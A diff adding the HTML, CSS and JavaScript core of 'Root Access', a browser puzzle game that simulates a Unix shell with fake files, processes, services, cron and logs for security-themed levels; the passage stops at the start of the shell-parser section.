@@ -1,0 +1,1165 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<!-- games-theme-head: added by build-play.py, picks dark or light mode before the page draws -->
+<script>{let t={};try{t=JSON.parse(localStorage.getItem('games.theme.v1'))||{}}catch(e){}document.documentElement.dataset.mode=(t.site||{})['rootaccess']||t.all||'dark'}</script>
+<!-- /games-theme-head -->
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Root Access</title>
+<meta name="claude:search" content="A terminal puzzle game played in a fully simulated Unix-like shell. Type real commands such as ls, grep, ps, kill, chmod, crontab and systemctl to find hidden flags, stop crypto-miners, fix permissions and trace intruders across twelve small machines. A green-on-black terminal sits beside a live log feed and a threat meter that climbs while you think.">
+<style>
+:root{color-scheme:dark;--bg:#07090d;--pane:#0d1218;--pane2:#121a23;--line:#1f2d3a;--ink:#d6e2ee;--dim:#7d8fa3;--ac:#6ef2a0;--acbg:#0f2a1c;--cy:#4fd6ff;--rd:#ff5d6c;--gd:#ffcc4d;--vi:#b99bff}
+:root[data-mode=light]{color-scheme:light;--bg:#eef1f7;--pane:#fff;--pane2:#e9edf5;--line:#c9d1df;--ink:#141a26;--dim:#55617a;--ac:#16824a;--acbg:#dff3e7;--cy:#0a7aab;--rd:#cf2a3e;--gd:#946800;--vi:#6a46c4}
+*{box-sizing:border-box}
+html,body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.45 ui-monospace,"Cascadia Mono","JetBrains Mono",Consolas,Menlo,monospace}
+button{font:inherit;color:inherit}
+header{display:flex;align-items:center;gap:10px;padding:10px 16px;border-bottom:1px solid var(--line);background:var(--pane);flex-wrap:wrap}
+header h1{font-size:17px;margin:0;letter-spacing:.2em;color:var(--ac)}
+.sp{flex:1}
+.stars{color:var(--gd);font-weight:700}
+.btn{background:var(--pane2);border:1px solid var(--line);border-radius:6px;padding:7px 13px;cursor:pointer}
+.btn:hover:not(:disabled){border-color:var(--ac)}
+.btn:focus-visible,.lv:focus-visible{outline:2px solid var(--ac);outline-offset:2px}
+.btn:disabled{opacity:.42;cursor:not-allowed}
+.btn.pri{background:var(--acbg);border-color:var(--ac);color:var(--ink)}
+.btn.sm{padding:4px 9px;font-size:13px}
+.btn kbd{font:inherit;font-size:11px;color:var(--dim);border:1px solid var(--line);border-radius:4px;padding:0 4px;margin-right:6px}
+main{max-width:1240px;margin:0 auto;padding:14px 16px 70px}
+[hidden]{display:none!important}
+.dim{color:var(--dim)}.ac{color:var(--ac)}.rd{color:var(--rd)}.gd{color:var(--gd)}
+.box{background:var(--pane);border:1px solid var(--line);border-radius:10px;padding:12px 14px}
+h2{font-size:13px;letter-spacing:.14em;text-transform:uppercase;color:var(--ac);margin:0 0 8px}
+/* menu */
+.hero{text-align:center;padding:26px 12px 14px}
+.hero .logo{font-size:clamp(28px,6vw,52px);letter-spacing:.22em;font-weight:800;color:var(--ac);margin:0 0 6px;padding-left:.22em}
+.hero .logo b{animation:cur 1.1s steps(1) infinite}
+@keyframes cur{50%{opacity:0}}
+.hero p{max-width:660px;margin:8px auto;color:var(--dim)}
+.lvls{display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:10px;margin:18px 0}
+.lv{text-align:left;background:var(--pane);border:1px solid var(--line);border-radius:10px;padding:11px 13px;cursor:pointer;display:flex;flex-direction:column;gap:3px;min-height:104px}
+.lv:hover:not(:disabled){border-color:var(--ac)}
+.lv:disabled{opacity:.45;cursor:not-allowed}
+.lv .no{font-size:11.5px;color:var(--dim);letter-spacing:.08em}
+.lv .nm{font-weight:700}
+.lv .tg{font-size:12px;color:var(--cy)}
+.lv .st{color:var(--gd);letter-spacing:.15em;margin-top:auto}
+.lv .st i{font-style:normal;color:var(--line)}
+.how{display:grid;grid-template-columns:repeat(auto-fit,minmax(230px,1fr));gap:12px}
+.how .box p{margin:0;color:var(--dim);font-size:14px}.how b{color:var(--ink)}
+/* play */
+.play{display:grid;grid-template-columns:minmax(0,1fr) 340px;grid-template-rows:auto 1fr;grid-template-areas:"term mission" "term side";gap:12px}
+.mission{grid-area:mission}.tcol{grid-area:term;min-width:0;position:relative}.side{grid-area:side;display:flex;flex-direction:column;gap:10px;min-width:0}
+.mission .no{font-size:11.5px;color:var(--dim);letter-spacing:.1em}
+.mission h2{font-size:15px;margin:2px 0 6px}
+.mission p{margin:0 0 8px;font-size:13.5px}
+.goals{list-style:none;margin:0;padding:0;font-size:13.5px}
+.goals li{display:flex;gap:8px;padding:3px 0}
+.goals li i{font-style:normal;color:var(--dim);flex:none;width:1.2em}
+.goals li.ok{color:var(--ac)}.goals li.ok i{color:var(--ac)}
+.goals li.pop{animation:pop .6s}
+@keyframes pop{30%{transform:translateX(6px)}}
+.term{background:#040806;border:1px solid var(--line);border-radius:10px;height:calc(100vh - 150px);min-height:380px;overflow-y:auto;padding:10px 12px;font-size:14px;line-height:1.42;color:#c4ecd2;cursor:text}
+.term:focus-within{border-color:#2f8f5c}
+#tout div{white-space:pre-wrap;word-break:break-word;min-height:1.42em}
+.inrow{display:flex;align-items:baseline}
+#prompt{white-space:pre;color:#6ef2a0}
+#tin{flex:1;min-width:30px;background:transparent;border:0;outline:0;color:#effff4;font:inherit;caret-color:#6ef2a0;padding:0;margin:0}
+.t-pr{color:#6ef2a0}.t-er{color:#ff7b86}.t-ok{color:#6ef2a0;font-weight:700}.t-hi{color:#c9b3ff}.t-dim{color:#6f8a7b}.t-hd{color:#e9fff1;font-weight:700}
+.t-di{color:#58c8ff;font-weight:700}.t-ex{color:#6ef2a0;font-weight:700}.t-mt{color:#ffd166;font-weight:700}
+.keys{display:flex;gap:6px;flex-wrap:wrap;margin-top:8px}
+.keys .btn{padding:5px 10px;font-size:13px}
+.pz{position:absolute;inset:0;display:grid;place-items:center;background:rgba(2,6,4,.78);border-radius:10px;z-index:2}
+.pz div{text-align:center;color:#c4ecd2}.pz b{display:block;font-size:22px;letter-spacing:.3em;color:#6ef2a0;margin-bottom:10px}
+.meter .row{display:flex;justify-content:space-between;font-size:13px}
+.bar{height:10px;background:var(--pane2);border-radius:5px;overflow:hidden;margin-top:6px;border:1px solid var(--line)}
+.bar i{display:block;height:100%;width:0;background:var(--gd);transition:width .3s}
+.bar.hot i{background:var(--rd)}.bar.calm i{background:var(--ac)}
+.bar.hot{animation:hot 1s infinite}
+@keyframes hot{50%{border-color:var(--rd)}}
+.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;text-align:center}
+.stats small{display:block;font-size:10.5px;letter-spacing:.12em;color:var(--dim);text-transform:uppercase}
+.stats b{font-size:15px}.stats b.over{color:var(--rd)}
+.feedbox{display:flex;flex-direction:column;min-height:0;flex:1}
+.feedbox h2{display:flex;align-items:center;gap:8px}
+.live{width:8px;height:8px;border-radius:50%;background:var(--rd);animation:cur 1.2s steps(1) infinite}
+.feed{font-size:12.5px;line-height:1.38;overflow-y:auto;flex:1;min-height:160px;max-height:calc(100vh - 470px)}
+.fl{padding:3px 0 3px 6px;border-left:2px solid transparent;animation:fin .5s ease-out;word-break:break-word}
+.fl time{color:var(--dim);margin-right:6px;font-size:11.5px}
+@keyframes fin{from{opacity:0;transform:translateY(5px);background:var(--pane2)}}
+.k-goal,.k-win{color:var(--ac);border-left-color:var(--ac)!important;font-weight:700}
+.k-found{color:var(--gd);border-left-color:var(--gd)!important}
+.k-meter,.k-fail,.k-intruder,.k-respawn,.k-undo{color:var(--rd);border-left-color:var(--rd)!important}
+.k-chat{color:var(--cy)}.k-nudge,.k-hint{color:var(--vi);border-left-color:var(--vi)!important}
+.k-story{color:var(--ac)}
+.status{min-height:22px;font-size:13.5px;color:var(--dim);margin-top:8px}
+.ov{position:fixed;inset:0;display:grid;place-items:center;background:rgba(3,5,9,.72);padding:16px;z-index:50}
+.ov .card{background:var(--pane);border:1px solid var(--ac);border-radius:12px;padding:20px 24px;max-width:440px;width:100%;text-align:center}
+.ov .card.bad{border-color:var(--rd)}
+.ov h3{margin:0 0 6px;letter-spacing:.12em;text-transform:uppercase;font-size:16px}
+.ov .big{font-size:34px;color:var(--gd);letter-spacing:.2em;margin:4px 0 8px}.ov .big i{font-style:normal;color:var(--line)}
+.ov dl{display:grid;grid-template-columns:1fr auto;gap:4px 14px;text-align:left;margin:10px 0 14px;font-size:14px}.ov dt{color:var(--dim)}.ov dd{margin:0;text-align:right}
+.ov .row{display:flex;gap:8px;justify-content:center;flex-wrap:wrap}
+.ov .lesson{font-size:13px;color:var(--dim);text-align:left;border-top:1px solid var(--line);padding-top:10px;margin:0 0 12px}
+.shake{animation:shk .4s}
+.glow{animation:glw .9s}.alarm{animation:alm .9s}
+@keyframes glw{30%{box-shadow:0 0 0 2px var(--ac),0 0 18px var(--ac)}}
+@keyframes alm{30%{box-shadow:0 0 0 2px var(--rd),0 0 18px var(--rd)}}
+@keyframes shk{25%{transform:translateX(-5px)}75%{transform:translateX(5px)}}
+@media (max-width:899px){
+ .play{grid-template-columns:1fr;grid-template-rows:none;grid-template-areas:"mission" "term" "side"}
+ .term{height:56vh;min-height:300px;font-size:13px}
+ #tin{font-size:16px}
+ .feed{max-height:220px}
+}
+@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<header>
+ <h1>ROOT ACCESS</h1>
+ <button class="btn sm" id="b-levels" hidden>Levels</button>
+ <span class="sp"></span>
+ <span id="games-bar-slot"></span>
+ <span class="stars" id="h-stars" title="Stars earned">★ 0</span>
+</header>
+<main>
+ <section id="s-menu">
+  <div class="hero"><div class="logo">ROOT ACCESS<b>_</b></div>
+   <p>Twelve small machines, each with a problem. Log in, type real shell commands and fix it: find the hidden flag, stop the crypto-miner, lock down the config, trace the intruder. Everything is simulated, so nothing touches your computer.</p></div>
+  <div class="lvls" id="lvls"></div>
+  <div class="how">
+   <div class="box"><h2>Type real commands</h2><p><b>ls, cd, cat, grep, find, ps, kill, chmod</b> and friends work like on a real Linux box, pipes included. <b>Tab</b> completes names, <b>Up/Down</b> recalls commands, <b>man</b> explains any of them.</p></div>
+   <div class="box"><h2>Watch the feed</h2><p>The panel beside the terminal streams the machine's logs live. New lines are clues: IP addresses, process names, failing jobs. Some machines have a <b>meter</b> climbing towards disaster.</p></div>
+   <div class="box"><h2>Earn stars</h2><p>★ fix the machine · ★ never use the <b>hint</b> command · ★ beat the time and command par. Idle for 15 s and a free nudge appears in the feed.</p></div>
+  </div>
+ </section>
+ <section id="s-play" hidden>
+  <div class="play">
+   <div class="box mission"><div class="no" id="m-no"></div><h2 id="m-name"></h2><p id="m-story"></p><ul class="goals" id="m-goals"></ul></div>
+   <div class="tcol">
+    <div class="term" id="term"><div id="tout" role="log" aria-label="Terminal output"></div><div class="inrow"><span id="prompt"></span><input id="tin" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" aria-label="Type a command and press Enter"></div></div>
+    <div class="pz" id="pz" hidden><div><b>PAUSED</b><button class="btn pri" id="b-resume"><kbd>Esc</kbd>Resume</button></div></div>
+    <div class="keys" id="keys">
+     <button class="btn" data-k="tab" title="Complete the command or file name"><kbd>Tab</kbd>complete</button>
+     <button class="btn" data-k="up" title="Previous command"><kbd>↑</kbd>prev</button>
+     <button class="btn" data-k="down" title="Next command"><kbd>↓</kbd>next</button>
+     <button class="btn" data-k="help" title="List the commands">help</button>
+     <button class="btn" data-k="hint" title="Direct hint, costs the no-hints star">hint</button>
+     <button class="btn" data-k="clear" title="Clear the screen"><kbd>Ctrl L</kbd>clear</button>
+     <button class="btn" data-k="pause" title="Pause"><kbd>Esc</kbd>pause</button>
+    </div>
+    <div class="status" id="status" aria-live="polite"></div>
+   </div>
+   <div class="side">
+    <div class="box meter" id="m-meter"><div class="row"><b id="mt-n"></b><span id="mt-v"></span></div><div class="bar" id="mt-bar"><i></i></div></div>
+    <div class="box stats"><div><small>Time</small><b id="u-t">0:00</b><small id="u-tp"></small></div><div><small>Commands</small><b id="u-c">0</b><small id="u-cp"></small></div><div><small>Hints</small><b id="u-h">0</b><small>used</small></div></div>
+    <div class="box feedbox"><h2><span class="live"></span>Live feed <span class="dim" id="f-host" style="text-transform:none;letter-spacing:0"></span></h2><div class="feed" id="feed"></div></div>
+   </div>
+  </div>
+ </section>
+</main>
+<div class="ov" id="ov" hidden></div>
+
+<script id="core">
+/* ---------- rules: a simulated Unix box with no page access, so node can test every level ---------- */
+const RA=(()=>{
+const KEY='rootaccess.save.v1',CLK=5,MIN=12,DAY='Dec 13';// the box clock runs 5x real time, so one cron minute is 12 s of play
+function prng(s){let a=(s>>>0)||0x9e3779b9;return()=>{a=(a+0x6D2B79F5)>>>0;let t=a;t=Math.imul(t^(t>>>15),t|1);t^=t+Math.imul(t^(t>>>7),t|61);return((t^(t>>>14))>>>0)/4294967296}}
+const ri=(r,a,b)=>a+Math.floor(r()*(b-a+1)),pk=(r,a)=>a[Math.floor(r()*a.length)];
+const J=a=>a.join('\n'),p2=n=>String(Math.floor(n)).padStart(2,'0');
+const hms=s=>{s=((Math.floor(s)%86400)+86400)%86400;return p2(s/3600)+':'+p2(s/60%60)+':'+p2(s%60)};
+const secs=c=>{const a=c.split(':').map(Number);return a[0]*3600+a[1]*60+(a[2]||0)};
+const MON=['Jan','Feb','Mar','Apr','May','Jun','Jul','Aug','Sep','Oct','Nov','Dec'];
+const dkey=d=>{const m=String(d).match(/^(\w{3})\s+(\d+)\s+(\d+):(\d+)/);return m?MON.indexOf(m[1])*1e6+m[2]*1e4+m[3]*100+ +m[4]:0};
+const hx=(r,n=6)=>{let s='';while(s.length<n)s+='0123456789abcdef'[ri(r,0,15)];return s};
+function fp(s){let h=0x811c9dc5,o='';for(let i=0;i<s.length;i++)h=Math.imul(h^s.charCodeAt(i),16777619)>>>0;const r=prng(h);const A='ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/';for(let k=0;k<43;k++)o+=A[Math.floor(r()*64)];return o}
+const kb=s=>'AAAAC3NzaC1lZDI1NTE5AAAAI'+fp(s+'#key');
+const GiB=1073741824;
+function hum(b){b=Math.max(0,Math.round(b));const U=['','K','M','G','T'];let v=b,i=0;while(v>=1024&&i<4){v/=1024;i++}return i?(v<10?(Math.ceil(v*10)/10).toFixed(1):String(Math.ceil(v)))+U[i]:String(b)}
+const fmtT=t=>Math.floor(t/60)+':'+p2(t%60);
+
+/* ---------- paths and permissions ---------- */
+const norm=p=>{const o=[];for(const s of p.split('/')){if(!s||s==='.')continue;if(s==='..')o.pop();else o.push(s)}return '/'+o.join('/')};
+const par=p=>p==='/'?'/':p.slice(0,p.lastIndexOf('/'))||'/';
+const bn=p=>p==='/'?'/':p.slice(p.lastIndexOf('/')+1);
+const home=g=>(g.users[g.user]||{h:'/'}).h;
+const abs=(g,p)=>norm(p.startsWith('/')?p:g.cwd+'/'+p);
+const kids=(g,d)=>Object.keys(g.fs).filter(k=>k!=='/'&&par(k)===d).sort();
+function perm(g,n,w,u){u=u||g.user;if(u==='root')return w!==1||n.t==='d'||(n.m&0o111)>0;const U=g.users[u]||{g:[]};const sh=n.o===u?6:U.g.includes(n.gr)?3:0;return((n.m>>sh)&w)>0}
+function look(g,p,u){if(p!=='/'){const ch=[];let d=par(p);for(;;){ch.unshift(d);if(d==='/')break;d=par(d)}
+  for(const c of ch){const n=g.fs[c];if(!n)return{e:'No such file or directory'};if(n.t!=='d')return{e:'Not a directory'};if(!perm(g,n,1,u))return{e:'Permission denied'}}}
+ const n=g.fs[p];return n?{n}:{e:'No such file or directory'}}
+const size=n=>n.t==='d'?4096:(n.sz!=null?n.sz:n.c.length+(n.c?1:0));
+function mstr(n){const m=n.m;let s=n.t==='d'?'d':'-';const r='rwxrwxrwx';for(let i=0;i<9;i++)s+=(m>>(8-i))&1?r[i]:'-';
+ if(m&0o4000)s=s.slice(0,3)+(m&0o100?'s':'S')+s.slice(4);if(m&0o1000)s=s.slice(0,9)+(m&1?'t':'T');return s}
+function chmodVal(spec,cur,dir){if(/^[0-7]{1,4}$/.test(spec))return parseInt(spec,8);let m=cur;
+ for(const part of spec.split(',')){const x=part.match(/^([ugoa]*)([+\-=])([rwxXst]*)$/);if(!x)return null;let who=x[1]||'a';if(who.includes('a'))who='ugo';
+  let bits=0,mask=0;for(const w of who){const sh=w==='u'?6:w==='g'?3:0;mask|=w==='u'?0o4700:w==='g'?0o2070:0o1007;
+   for(const p of x[3]){if(p==='r')bits|=4<<sh;if(p==='w')bits|=2<<sh;if(p==='x'||(p==='X'&&(dir||cur&0o111)))bits|=1<<sh;if(p==='s'&&w!=='o')bits|=w==='u'?0o4000:0o2000;if(p==='t')bits|=0o1000}}
+  if(x[2]==='+')m|=bits;else if(x[2]==='-')m&=~bits;else m=(m&~mask)|bits}
+ return m}
+const globRe=(p,i)=>{let r='';for(const c of p)r+=c==='*'?'.*':c==='?'?'.':/[.+^${}()|\\]/.test(c)?'\\'+c:c;try{return new RegExp('^'+r+'$',i?'i':'')}catch(e){return /^$/}};
+function bre(p){let r='';for(let i=0;i<p.length;i++){const c=p[i];if(c==='\\'&&i+1<p.length){const d=p[++i];r+='|(){}?+'.includes(d)?d:'\\'+d}else r+='|(){}?+'.includes(c)?'\\'+c:c}return r}
+function mkRe(p,f,gl){let s=f.F?p.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'):f.E?p:bre(p);if(f.w)s='\\b(?:'+s+')\\b';if(f.x)s='^(?:'+s+')$';try{return new RegExp(s,(f.i?'i':'')+(gl?'g':''))}catch(e){return null}}
+
+/* ---------- the live machine ---------- */
+const clock=g=>secs(g.L.clock)+g.t*CLK;
+const nowD=g=>DAY+' '+hms(clock(g)).slice(0,5);
+function beat(g,k,s){g.beats.push({t:Math.round(g.t*100)/100,k,s,ts:hms(clock(g))});g.nextAmb=Math.max(g.nextAmb,g.t+1.6)}
+function emit(g,k,src,msg,file,raw){const ts=hms(clock(g));
+ if(file&&g.fs[file]&&g.fs[file].t==='f'){const n=g.fs[file];let c=(n.c?n.c+'\n':'')+(raw||`${DAY} ${ts} ${g.L.host} ${src}: ${msg}`);const ls=c.split('\n');if(ls.length>400)c=ls.slice(-400).join('\n');n.c=c;n.d=nowD(g)}
+ beat(g,k,src?src+': '+msg:msg)}
+const SIGN={HUP:1,INT:2,KILL:9,TERM:15};
+const pname=p=>{const c=p.cmd;if(c[0]==='[')return c;if(/^sshd:/.test(c))return 'sshd';const w=c.split(' ')[0];return bn(w).replace(/^-/,'')};
+const alive=(g,x)=>g.procs.some(p=>typeof x==='number'?p.pid===x:x.test(p.cmd));
+const pidOf=(g,re)=>{const p=g.procs.find(q=>re.test(q.cmd));return p?p.pid:0};
+const gone=(g,p)=>!g.fs[p];
+const mode=(g,p)=>g.fs[p]?g.fs[p].m:0;
+const cronHas=(g,p,re)=>{const n=g.fs[p];return !!n&&n.t==='f'&&n.c.split('\n').some(l=>!/^\s*#/.test(l)&&re.test(l))};
+const cronAny=(g,re)=>Object.keys(g.fs).some(k=>(k==='/etc/crontab'||k.startsWith('/etc/cron.d/')||k.startsWith('/var/spool/cron/crontabs/'))&&cronHas(g,k,re));
+function mkP(a){const x=a[7]||{};return Object.assign({pid:a[0],ppid:a[1],u:a[2],cpu:a[3],mem:a[4],tty:a[5],cmd:a[6],st:'Nov28',time:'0:00'},x)}
+function spawn(g,t,net){g.pidN+=ri(g.r,3,40);const p=Object.assign({},t,{pid:g.pidN,st:hms(clock(g)).slice(0,5),time:'0:00'});g.procs.push(p);
+ if(net)g.net.push(Object.assign({p:'tcp',st:'ESTABLISHED',prog:pname(p)},net,{pid:p.pid}));return p}
+function die(g,p,sig){const i=g.procs.indexOf(p);if(i<0)return;g.procs.splice(i,1);
+ g.net=g.net.filter(c=>c.pid!==p.pid||(c.st==='LISTEN'&&c.svc));
+ if(/^sshd: \S+@/.test(p.cmd))for(const c of g.procs.filter(q=>q.ppid===p.pid&&!q.nohup&&!q.me))die(g,c,'HUP');
+ if(p.cmd[0]==='-'){const pp=g.procs.find(q=>q.pid===p.ppid&&/^sshd: \S+@/.test(q.cmd));if(pp)die(g,pp,'HUP')}
+ if(p.cpu>=40)emit(g,'cpu','monitor',`CPU load dropping: pid ${p.pid} (${pname(p)}) was using ${p.cpu.toFixed(0)}%`);
+ const H=g.L.on&&g.L.on.kill;if(H)H(g,p,sig);
+ const s=p.svc&&g.svcs[p.svc];
+ if(s&&s.pid===p.pid){if(s.active&&s.rs){const nm=p.svc;emit(g,'svc','systemd[1]',`${nm}.service: Main process exited, code=killed, status=${SIGN[sig]||15}/SIG${sig}`,'/var/log/syslog');s.n=(s.n||0)+1;
+   g.later.push([g.t+1.2,()=>{if(!s.active||alive(g,s.pid))return;emit(g,'svc','systemd[1]',`${nm}.service: Scheduled restart job, restart counter is at ${s.n}.`,'/var/log/syslog');startSvc(g,nm)}])}
+  else s.active=false}}
+function startSvc(g,nm){const s=g.svcs[nm];if(s.exe&&!g.fs[s.exe]){s.active=false;emit(g,'svc','systemd[1]',`${nm}.service: Failed to execute ${s.exe}: No such file or directory`,'/var/log/syslog');return null}
+ const p=spawn(g,s.tpl);s.pid=p.pid;s.active=true;s.since=hms(clock(g));for(const c of g.net)if(c.svc===nm&&c.st==='LISTEN')c.pid=p.pid;
+ emit(g,'svc','systemd[1]',`Started ${nm}.service - ${s.d}.`,'/var/log/syslog');const H=g.L.on&&g.L.on.start;if(H)H(g,nm,p);return p}
+
+const SYSU={daemon:[1,'daemon','/usr/sbin'],'www-data':[33,'www-data','/var/www'],syslog:[104,'syslog,adm','/home/syslog']};
+function newGame(li,seed){const L=LEVELS[li],r0=prng(seed||1);
+ const g={L,li,t:0,r:r0,user:L.user,su:[],cwd:L.cwd,old:null,fs:{},users:{},procs:[],svcs:{},net:[],hist:[],cmds:0,hints:0,hstep:{},sub:{},gok:[],done:false,win:false,fail:'',res:null,
+  beats:[],meter:0,mw:{},mstop:false,nextAmb:1.6,nextMin:MIN,min:0,later:[],fl:{},clue:{},idle:0,nextNudge:15,pidN:5200+ri(r0,0,500),si:0,sudoOk:false,last:0};
+ g.users.root={uid:0,g:['root'],h:'/root'};
+ const addU=(n,a)=>{g.users[n]={uid:a[0],g:(a[1]||n).split(','),h:a[2]||'/home/'+n,sys:a[3]}};
+ for(const n in SYSU)addU(n,SYSU[n].concat(1));for(const n in L.users)addU(n,L.users[n]);
+ const add=(p,t,o,gr,m,c,x)=>{g.fs[p]=Object.assign({t,o,gr,m,c:c||'',d:L.date||'Nov 28 09:12'},x||{})};
+ const hown=p=>{const m=p.match(/^\/home\/([^/]+)/);return m&&g.users[m[1]]?m[1]:'root'};
+ const ens=p=>{if(g.fs[p])return;ens(par(p));const o=hown(p);add(p,'d',o,o,/^\/(tmp|var\/tmp|dev\/shm)$/.test(p)?0o1777:0o755)};
+ const put=spec=>{for(const k in spec){let v=spec[k];if(typeof v==='string')v=[v];const [c,og,m,x]=v,p=norm(k);ens(par(p));const ow=og?og.split(':'):[hown(p)],o=ow[0],gr=ow[1]||o;
+  if(k.endsWith('/')){if(g.fs[p])Object.assign(g.fs[p],{o,gr,m:m!=null?m:0o755},x||{});else add(p,'d',o,gr,m!=null?m:0o755,'',x)}else add(p,'f',o,gr,m!=null?m:0o644,c,x)}};
+ add('/','d','root','root',0o755);
+ const pw=Object.keys(g.users).map(n=>{const U=g.users[n];return `${n}:x:${U.uid}:${U.uid}:${n}:${U.h}:${U.sys?'/usr/sbin/nologin':'/bin/bash'}`});
+ const base={'/bin/':'','/usr/bin/':'','/usr/sbin/':'','/etc/hostname':L.host,'/etc/passwd':J(pw),'/etc/shadow':[J(Object.keys(g.users).map(n=>`${n}:${g.users[n].sys?'*':'$6$'+fp(n).slice(0,8)+'$'+fp(n+'pw').slice(0,30)}:20400:0:99999:7:::`)),'root:shadow',0o640],
+  '/etc/crontab':J(['# /etc/crontab: system-wide crontab','SHELL=/bin/sh','# m h dom mon dow user  command','17 *  * * *  root  cd / && run-parts --report /etc/cron.hourly','25 6  * * *  root  test -x /usr/sbin/anacron || run-parts --report /etc/cron.daily']),
+  '/etc/cron.d/':'','/root/':['','root',0o700],'/tmp/':['','root',0o1777],'/var/tmp/':['','root',0o1777],'/var/log/':['','root:syslog',0o775],
+  '/var/log/auth.log':['','syslog:adm',0o640],'/var/log/syslog':['','syslog:adm',0o640],'/var/spool/cron/crontabs/':['','root:crontab',0o1730],'/home/':''};
+ for(const n in g.users){const U=g.users[n];if(U.sys||n==='root'||U.h==='/root')continue;base[U.h+'/']=['',n+':'+n,0o750];base[U.h+'/.bashrc']=['# ~/.bashrc\nalias ll="ls -la"',n+':'+n,0o644]}
+ put(base);put(L.fs(g));
+ const bash=L.bash||2290,from=L.from||'10.0.0.8';
+ for(const a of [[1,0,'root',0,0.3,'?','/sbin/init'],[2,0,'root',0,0,'?','[kthreadd]'],[430,1,'syslog',0,0.2,'?','/usr/sbin/rsyslogd -n -iNONE',{svc:'rsyslog'}],[612,1,'root',0,0.3,'?','sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups',{svc:'ssh'}],[701,1,'root',0,0.1,'?','/usr/sbin/cron -f -P',{svc:'cron'}],
+  [bash-4,612,'root',0,0.1,'?',`sshd: ${L.user}@pts/0`,{st:L.clock.slice(0,5)}],[bash,bash-4,L.user,0,0.1,'pts/0','-bash',{me:1,st:L.clock.slice(0,5)}]].concat(L.procs||[]))g.procs.push(mkP(a));
+ const SV=Object.assign({ssh:{d:'OpenBSD Secure Shell server',pid:612},cron:{d:'Regular background program processing daemon',pid:701},rsyslog:{d:'System Logging Service',pid:430}},L.svcs||{});
+ for(const nm in SV){const s=Object.assign({en:1,rs:1,active:true},SV[nm]);const p=g.procs.find(q=>q.pid===s.pid);s.tpl=Object.assign({},p);delete s.tpl.pid;s.unit=g.fs['/etc/systemd/system/'+nm+'.service']?'/etc/systemd/system/'+nm+'.service':'/lib/systemd/system/'+nm+'.service';g.svcs[nm]=s}
+ const ip=L.ip||'10.0.0.5';
+ g.net.push({p:'tcp',l:'0.0.0.0:22',r:'0.0.0.0:*',st:'LISTEN',pid:612,prog:'sshd',svc:'ssh'},{p:'tcp',l:ip+':22',r:from+':5'+ri(r0,1000,9999),st:'ESTABLISHED',pid:bash-4,prog:'sshd: '+L.user});
+ for(const c of L.net||[])g.net.push(Object.assign({p:'tcp',st:'ESTABLISHED'},c));
+ g.who=[[L.user,'pts/0',from,L.clock.slice(0,5),bash]].concat(L.who||[]);
+ g.ip=ip;g.from=from;if(L.init)L.init(g);
+ g.gok=L.goals.map(G=>!G.a&&!!G.ok(g));
+ if(L.meter&&L.meter.calc){g.meter=L.meter.calc(g);for(const th of [50,75,90])if(g.meter>=th)g.mw[th]=1}
+ if(L.meter&&L.meter.stop)g.mstop=!!L.meter.stop(g);
+ beat(g,'story',`Connected to ${L.host} as ${L.user}. ${L.goals.length} goal${L.goals.length>1?'s':''} to clear.`);
+ return g}
+
+function tick(g,dt){if(g.done)return;g.t+=dt;const L=g.L;
+ for(const x of g.later.filter(x=>g.t>=x[0])){g.later.splice(g.later.indexOf(x),1);x[1]()}
+ const SC=L.script||[];while(g.si<SC.length&&g.t>=SC[g.si][0]){const [,k,src,msg,file,fn]=SC[g.si++];if(fn)fn(g);emit(g,k,src,msg,file)}
+ if(g.t>=g.nextMin){g.nextMin+=MIN;g.min++;if(L.cron)L.cron(g)}
+ if(L.tick)L.tick(g,dt);
+ if(g.t>=g.nextAmb){for(let k=0;k<16;k++){const e=pk(g.r,L.amb)(g,g.r);if(e){emit(g,...e);break}}g.nextAmb=g.t+2+g.r()*2.4}
+ meter(g,dt);
+ if(!g.done&&g.t-g.idle>=g.nextNudge){g.nextNudge+=45;nudge(g)}
+ check(g)}
+function meter(g,dt){const M=g.L.meter;if(!M||g.done)return;const st=M.stop?!!M.stop(g):false;
+ if(st!==g.mstop){g.mstop=st;beat(g,'meter',st?`${M.n} halted. ${M.ok||''}`:`${M.n} is climbing again!`)}
+ if(M.calc)g.meter=M.calc(g);else if(!st)g.meter+=M.rate*dt;g.meter=Math.max(0,Math.min(100,g.meter));
+ [50,75,90].forEach((th,i)=>{if(g.meter>=th&&!g.mw[th]){g.mw[th]=1;beat(g,'meter',`${M.n} ${th}%: ${M.warn[i]}`);if(M.at)M.at(g,th)}else if(g.meter<th-8)g.mw[th]=0});
+ if(g.meter>=100){g.done=true;g.fail=M.fail;if(M.end)M.end(g);beat(g,'fail',M.fail)}}
+const meterLabel=g=>{const M=g.L.meter;return M?(M.lab?M.lab(g):Math.floor(g.meter)+'%'):''};
+function check(g){if(g.done&&!g.win)return;const L=g.L;let all=true;
+ L.goals.forEach((G,i)=>{const ok=G.a?!!g.sub[i]:!!G.ok(g);if(ok&&!g.gok[i]){g.gok[i]=true;beat(g,'goal','✓ '+G.t)}else if(!ok&&g.gok[i]){g.gok[i]=false;beat(g,'undo','✗ Undone: '+G.t)}if(!ok)all=false});
+ if(all&&!g.done){g.done=true;g.win=true;g.res=result(g);beat(g,'win',`${L.host} secured in ${fmtT(Math.round(g.t))} with ${g.cmds} command${g.cmds===1?'':'s'}.`)}}
+function result(g){const P=g.L.par;const s=[true,g.hints===0,g.t<=P[0]&&g.cmds<=P[1]];return{stars:s,n:s.filter(Boolean).length,t:g.t,c:g.cmds,h:g.hints}}
+function nudge(g){const i=g.gok.findIndex(x=>!x);if(i<0)return;const G=g.L.goals[i];beat(g,'nudge','Stuck? '+(G.n||G.h[0]))}
+function touch(g){g.idle=g.t;g.nextNudge=15}
+
+/* ---------- the shell: lexer, globbing, pipes, redirects ---------- */
